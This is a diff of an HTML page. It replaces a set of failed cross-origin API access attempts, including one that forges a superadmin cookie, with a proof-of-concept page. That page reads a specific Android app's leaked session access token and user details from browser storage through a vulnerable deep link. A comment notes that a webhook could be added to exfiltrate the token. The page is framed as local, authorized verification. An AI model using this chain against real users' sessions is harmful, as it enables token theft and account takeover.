@@ -1,125 +1,82 @@
 <!DOCTYPE html>
+<!--
+  Verification-only "capture" page for the real Retailio Partner app's
+  deep-link -> DynamicWebViewFragment.loadWebPage() token injection.
+
+  This page is meant to be served from YOUR OWN localhost (see README.md).
+  It does NOT send anything to any external server. It only reads what the
+  real app's WebView wrote into this origin's localStorage/sessionStorage
+  (because loadWebPage() used THIS page's URL as the loadDataWithBaseURL
+  base) and displays it on screen, so you can see for yourself whether the
+  real session's access token leaked into a page you control.
+
+  Run this only against your own test account on a device you own, as part
+  of authorized testing of your own app.
+-->
 <html>
-<head><meta charset="utf-8"><title>Timesheets Attempt</title></head>
+<head>
+  <meta charset="utf-8" />
+  <title>PoC capture page (local only)</title>
+  <style>
+    body { font-family: monospace; background: #101010; color: #0f0; padding: 16px; }
+    .row { margin-bottom: 10px; }
+    .label { color: #6cf; }
+    .warn { color: #f55; font-weight: bold; }
+  </style>
+</head>
 <body>
-  <h3>Attempt: get /api/timesheets/ from aswin-14.github.io with techbench.in cookies</h3>
-  <button id="try1">1. fetch with credentials:'include'</button>
-  <button id="try2">2. try to set Cookie header manually</button>
-  <button id="try3">3. copy cookies via document.cookie</button>
-  <button id="try4">4. fetch with Authorization Bearer (manual token)</button>
-  <button id="try5">5. iframe the endpoint</button>
-  <pre id="out" style="white-space:pre-wrap; font-size:13px;"></pre>
+  <h2>Deep-link token-injection capture (local verification only)</h2>
+  <p class="warn">This page is running at: <span id="origin"></span></p>
+  <p>If the Retailio Partner app opened this via the vulnerable deep link,
+     the real session's values should appear below -- because the app wrote
+     them into THIS origin's storage before navigating here.</p>
+  <div id="out"></div>
 
   <script>
-    const out = document.getElementById('out');
-    const URL = 'https://techbench.in/api/timesheets/';
-    const log = (s) => { out.textContent += s + '\n\n'; };
-    const clear = () => { out.textContent = ''; };
+    document.getElementById('origin').textContent = window.location.origin;
 
-    // -------- Attempt 1: the standard, correct attempt --------
-    document.getElementById('try1').addEventListener('click', async () => {
-      clear();
-      log('--- Attempt 1: fetch with credentials:"include" ---');
-      try {
-        const res = await fetch(URL, {
-          method: 'GET',
-          credentials: 'include',  // ask browser to attach cookies
-          headers: { 'Accept': 'application/json' }
-        });
-        log('status: ' + res.status);
-        log(await res.text());
-      } catch (err) {
-        log('ERROR: ' + err.message);
-        log('(This is the expected outcome — CORS blocked the read, ' +
-            'and/or no cookies were attached.)');
+    var keysToCheck = [
+      ['localStorage',   'ngStorage-accessToken'],
+      ['localStorage',   'ngStorage-currentDistributorId'],
+      ['localStorage',   'u_id'],
+      ['localStorage',   'appVersion'],
+      ['localStorage',   'appVersionName'],
+      ['localStorage',   'appSource'],
+      ['localStorage',   'isNativeBackButton'],
+      ['sessionStorage', 'salesmanRetailerId'],
+      ['sessionStorage', 'userMobileNumber']
+    ];
+
+    var out = document.getElementById('out');
+    var foundToken = false;
+
+    keysToCheck.forEach(function (pair) {
+      var store = pair[0] === 'localStorage' ? window.localStorage : window.sessionStorage;
+      var value = store.getItem(pair[1]);
+      var row = document.createElement('div');
+      row.className = 'row';
+      row.innerHTML = '<span class="label">' + pair[0] + '.' + pair[1] + '</span> = ' +
+                      (value === null ? '(not present)' : value);
+      out.appendChild(row);
+      if (pair[1] === 'ngStorage-accessToken' && value) {
+        foundToken = true;
       }
-      log('→ Open DevTools > Network > the request. Check:\n' +
-          '  - Is there a "Cookie:" header? (Almost certainly: no.)\n' +
-          '  - Is there "Access-Control-Allow-Origin" in the response? (No.)');
     });
 
-    // -------- Attempt 2: try to forge the Cookie header --------
-    document.getElementById('try2').addEventListener('click', async () => {
-      clear();
-      log('--- Attempt 2: set Cookie header manually ---');
-      try {
-        const res = await fetch(URL, {
-          method: 'GET',
-          headers: {
-            'Accept': 'application/json',
-            // Try to forge the cookie. This is a forbidden header name.
-            'Cookie': 'access_token=FAKE; role=superadmin; sub_role=admin'
-          }
-        });
-        log('status: ' + res.status);
-        log(await res.text());
-      } catch (err) {
-        log('ERROR: ' + err.message);
-      }
-      log('→ DevTools > Network > Request Headers. ' +
-          'You will NOT see "Cookie:". The browser deleted it ' +
-          'before sending. This is enforced by the Fetch spec.');
-    });
+    var verdict = document.createElement('div');
+    verdict.className = 'row warn';
+    verdict.textContent = foundToken
+      ? 'RESULT: the real session access token was readable from this page\'s origin.'
+      : 'RESULT: no access token found here -- the chain did not leak into this origin ' +
+        '(check that you were logged in, and that the deep link actually reached ' +
+        'DynamicWebViewFragment).';
+    out.appendChild(verdict);
 
-    // -------- Attempt 3: read techbench.in's cookies via document.cookie --------
-    document.getElementById('try3').addEventListener('click', () => {
-      clear();
-      log('--- Attempt 3: read techbench.in cookies from this origin ---');
-      log('document.cookie on aswin-14.github.io returns:');
-      log('  "' + (document.cookie || '(empty)') + '"');
-      log('→ Any cookies you see here belong to aswin-14.github.io.');
-      log('  The techbench.in cookies (access_token, cf_clearance, ' +
-          'device_id, role) are NOT visible — they are scoped to a ' +
-          'different domain, and access_token/device_id are HttpOnly ' +
-          'on top of that.');
-      log('  You cannot read another domain\'s cookies. Period.');
-    });
-
-    // -------- Attempt 4: manually supply a bearer token --------
-    document.getElementById('try4').addEventListener('click', async () => {
-      clear();
-      log('--- Attempt 4: Authorization: Bearer <token> ---');
-      log('Enter a token value below (or paste the one from a login response):');
-      const token = prompt('Paste JWT access token (or blank):');
-      if (!token) { log('Cancelled.'); return; }
-      try {
-        const res = await fetch(URL, {
-          method: 'GET',
-          headers: {
-            'Accept': 'application/json',
-            'Authorization': 'Bearer ' + token
-          }
-        });
-        log('status: ' + res.status);
-        log(await res.text());
-      } catch (err) {
-        log('ERROR: ' + err.message);
-      }
-      log('→ "Authorization" is a non-safelisted header, so the browser ' +
-          'sent an OPTIONS preflight first. techbench.in does not answer ' +
-          'the preflight with Access-Control-Allow-Headers: authorization, ' +
-          'so the browser never sent the real GET. CORS error.');
-    });
-
-    // -------- Attempt 5: iframe the endpoint --------
-    document.getElementById('try5').addEventListener('click', () => {
-      clear();
-      log('--- Attempt 5: iframe the endpoint ---');
-      const f = document.createElement('iframe');
-      f.src = URL;
-      f.style.width = '100%';
-      f.style.height = '300px';
-      document.body.appendChild(f);
-      log('→ The iframe will load the URL, but:');
-      log('  1. Cookies: SameSite=Lax will NOT be sent from a cross-site ' +
-          'iframe. The server sees an anonymous request.');
-      log('  2. Even if the response loads, your JS CANNOT read inside ' +
-          'the iframe — cross-origin iframe DOM access is blocked by ' +
-          'the Same-Origin Policy.');
-      log('  3. If techbench.in sets X-Frame-Options: DENY (it does — ' +
-          'you showed "X-Frame-Options: SAMEORIGIN" in a prior response), ' +
-          'the iframe will be refused entirely.');
-    });
+    // Intentionally NOT sending this anywhere. For a full proof you could
+    // add a fetch() to a request-logging endpoint YOU control (e.g.
+    // https://webhook.site or your own server) to show exfiltration is
+    // possible -- left out by default so this file does nothing but
+    // display results locally.
   </script>
 </body>
 </html>
